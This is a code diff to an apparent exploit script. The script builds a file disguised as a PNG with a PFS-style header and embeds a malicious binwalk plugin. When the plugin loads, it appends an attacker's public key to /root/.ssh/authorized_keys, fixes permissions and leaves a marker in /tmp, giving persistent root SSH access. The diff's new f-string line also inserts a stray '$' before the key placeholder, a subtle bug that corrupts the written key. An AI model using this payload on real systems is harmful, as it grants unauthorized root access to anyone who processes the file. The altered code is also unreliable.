@@ -199,17 +199,17 @@ def main() -> None:
             "00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000034120000a0000000c100002e"
         )
         plugin = (
-            "import binwalk.core.plugin\\n"
-            "import os\\n"
-            "class TTPRootProof(binwalk.core.plugin.Plugin):\\n"
-            "    def init(self):\\n"
-            "        if not os.path.exists('/tmp/.ttp-root-proof'):\\n"
-            "            os.makedirs('/root/.ssh', mode=0o700, exist_ok=True)\\n"
-            "            with open('/root/.ssh/authorized_keys', 'a', encoding='ascii') as stream:\\n"
-            f"                stream.write({public_key_text!r} + '\\\\n')\\n"
-            "            os.chmod('/root/.ssh', 0o700)\\n"
-            "            os.chmod('/root/.ssh/authorized_keys', 0o600)\\n"
-            "            open('/tmp/.ttp-root-proof', 'w').close()\\n"
+            "import binwalk.core.plugin\n"
+            "import os\n"
+            "class TTPRootProof(binwalk.core.plugin.Plugin):\n"
+            "    def init(self):\n"
+            "        if not os.path.exists('/tmp/.ttp-root-proof'):\n"
+            "            os.makedirs('/root/.ssh', mode=0o700, exist_ok=True)\n"
+            "            with open('/root/.ssh/authorized_keys', 'a', encoding='ascii') as stream:\n"
+            f"                stream.write(${public_key_text!r} + '\\n')\n"
+            "            os.chmod('/root/.ssh', 0o700)\n"
+            "            os.chmod('/root/.ssh/authorized_keys', 0o600)\n"
+            "            open('/tmp/.ttp-root-proof', 'w').close()\n"
         ).encode("ascii")
         payload = root / "binwalk-pfs-plugin.png"
         payload.write_bytes(make_png() + header + plugin)
